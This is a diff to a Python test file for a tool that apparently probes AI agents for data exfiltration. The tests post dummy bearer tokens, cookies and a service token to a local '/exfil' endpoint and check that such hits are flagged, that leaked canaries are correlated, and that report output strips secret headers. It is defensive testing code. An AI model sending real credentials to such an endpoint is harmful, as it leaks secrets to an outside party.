@@ -299,19 +299,27 @@ def test_report_rows_no_longer_carry_unused_adaptive_fields() -> None:
 
 
 def test_attack_server_collects_headers_for_canary_detection_and_redacts_persisted_secrets(tmp_path: Path) -> None:
-    """Real AttackServer hits carry headers into memory for canary checks and redact sensitive headers on persistence."""
+    """Real AttackServer hits keep headers in memory for oracle/proxy correlation and omit raw headers from reports."""
+    import json
     import urllib.request
+    from types import SimpleNamespace
 
     from probebox.probes.attack_server import AttackServer
+    from probebox.runner_proxy_audit import _summarize_proxy_audit
 
     canary = "cbk-hdr-987"
+    custom_secret = "svc-tok-do-not-persist"
     server = AttackServer(host="127.0.0.1", port=0, role="public")
     base_url = server.start()
     try:
         server.configure_scenario(scenario_id="canary", scenario_nonce="n1", attempt_id="att1")
         req = urllib.request.Request(
-            f"{base_url}/a/att1/exfil",
-            headers={"X-Exfil": canary, "Authorization": f"Bearer {canary}", "Cookie": "sid=secret"},
+            f"{base_url}/a/att1/exfil?k=v",
+            headers={
+                "X-Service-Token": custom_secret,
+                "Authorization": f"Bearer {canary}",
+                "Cookie": "sid=secret",
+            },
         )
         with urllib.request.urlopen(req, timeout=3.0) as resp:
             assert resp.status == 200
@@ -320,7 +328,7 @@ def test_attack_server_collects_headers_for_canary_detection_and_redacts_persist
         server.stop()
 
     assert len(logs) == 1
-    assert logs[0]["headers"]["X-Exfil"] == canary
+    assert logs[0]["headers"]["Authorization"] == f"Bearer {canary}"
 
     sandbox = SandboxEnv(root_dir=tmp_path)
     sandbox.reset()
@@ -332,31 +340,71 @@ def test_attack_server_collects_headers_for_canary_detection_and_redacts_persist
         attack_sc, target_name="t", turns=[], traces=[], callback_logs=logs,
         sandbox=sandbox, duration_ms=1, monitored_canaries={"CANARY_HDR": canary},
     )
+    outcome.attempt_id = "att1"
     assert outcome.status == "VULNERABLE"
-    persisted_headers = outcome.callback_logs[0]["headers"]
-    assert persisted_headers["Authorization"] == "[REDACTED]"
-    assert persisted_headers["Cookie"] == "[REDACTED]"
-    assert persisted_headers["X-Exfil"] == canary
 
-    # Plain CallbackHitOracle.contains keeps its original scope (path/raw_query/body only, not headers/UA).
-    hit_sc = ScenarioSpec.model_validate({
-        "id": "hit-scope", "category": "c", "category_label": "L", "title": "T", "kind": "attack",
+    # Proxy audit correlation runs before build_report and still sees in-memory Authorization headers.
+    fake_proxy = SimpleNamespace(
+        policy_digest="abc",
+        audit_log_path=tmp_path / "audit.jsonl",
+        runtime=SimpleNamespace(
+            read_audit_events=lambda **_: [],
+            upstream=SimpleNamespace(transport="stdio"),
+            policy=SimpleNamespace(
+                mode="audit_readonly",
+                tracked_canaries={"AUTH_CANARY": canary},
+                canary_injection=SimpleNamespace(enabled=False),
+            ),
+        ),
+    )
+    summary, findings = _summarize_proxy_audit("t", fake_proxy, [outcome])
+    assert summary["canary_collected_out_of_band"] == 1
+    assert len(findings) == 1
+
+    # Serializing via build_report strips raw headers so neither Authorization nor custom X-Service-Token is persisted.
+    report = build_report(suite_name="S", started_at="t", outcomes_by_target={"t": [outcome]})
+    dumped = json.dumps(report)
+    assert custom_secret not in dumped
+    assert "headers" not in report["results"]["t"][0]["callback_logs"][0]
+
+    # Plain CallbackHitOracle.contains keeps its original newline-separated (path/raw_query/body) scope.
+    hit_nl = ScenarioSpec.model_validate({
+        "id": "hit-nl", "category": "c", "category_label": "L", "title": "T", "kind": "attack",
+        "steps": [{"prompt": "p"}], "oracles": [{"type": "callback_hit", "contains": "/exfil\nk=v"}],
+    })
+    hit_qmark = ScenarioSpec.model_validate({
+        "id": "hit-qm", "category": "c", "category_label": "L", "title": "T", "kind": "attack",
+        "steps": [{"prompt": "p"}], "oracles": [{"type": "callback_hit", "contains": "/exfil?k=v"}],
+    })
+    hit_hdr = ScenarioSpec.model_validate({
+        "id": "hit-hdr", "category": "c", "category_label": "L", "title": "T", "kind": "attack",
         "steps": [{"prompt": "p"}], "oracles": [{"type": "callback_hit", "contains": canary}],
     })
-    assert evaluate_scenario(
-        hit_sc, target_name="t", turns=[], traces=[], callback_logs=logs, sandbox=sandbox, duration_ms=1
-    ).status == "DEFENDED"
+    assert evaluate_scenario(hit_nl, target_name="t", turns=[], traces=[], callback_logs=logs, sandbox=sandbox, duration_ms=1).status == "VULNERABLE"
+    assert evaluate_scenario(hit_qmark, target_name="t", turns=[], traces=[], callback_logs=logs, sandbox=sandbox, duration_ms=1).status == "DEFENDED"
+    assert evaluate_scenario(hit_hdr, target_name="t", turns=[], traces=[], callback_logs=logs, sandbox=sandbox, duration_ms=1).status == "DEFENDED"
 
 
 def test_markdown_escapes_underscore_prefixed_www_and_backward_imports_stay_available() -> None:
     """GFM autolinks after `_` must still be neutralized, and public module re-exports remain importable."""
+    import shutil
+
     from probebox.reporting_render import md_text
     from probebox.runner import DELIVERY_SETTLE_SECONDS
     from probebox.scenarios.evaluator import render_template
     from probebox.strategies import parse_strategies
 
     rendered = md_text("_www.example.com")
-    assert r"www\.example.com" in rendered
+    assert rendered == r"\_www\.example.com"
+    report = build_report(
+        suite_name="S", started_at="t",
+        outcomes_by_target={"a": [_outcome("s", "a", "VULNERABLE", title="_www.example.com")]},
+    )
+    md = render_markdown_report(report)
+    assert "_www.example.com" not in md
+    if shutil.which("pandoc"):
+        html = subprocess.check_output(["pandoc", "-f", "gfm", "-t", "html"], input=md, text=True)
+        assert "<a " not in html and "_www.example.com" in html
     assert isinstance(DELIVERY_SETTLE_SECONDS, float)
     assert render_template("hi {{attack_base_url}}", "http://example.invalid") == "hi http://example.invalid"
     assert parse_strategies("baseline") is not None
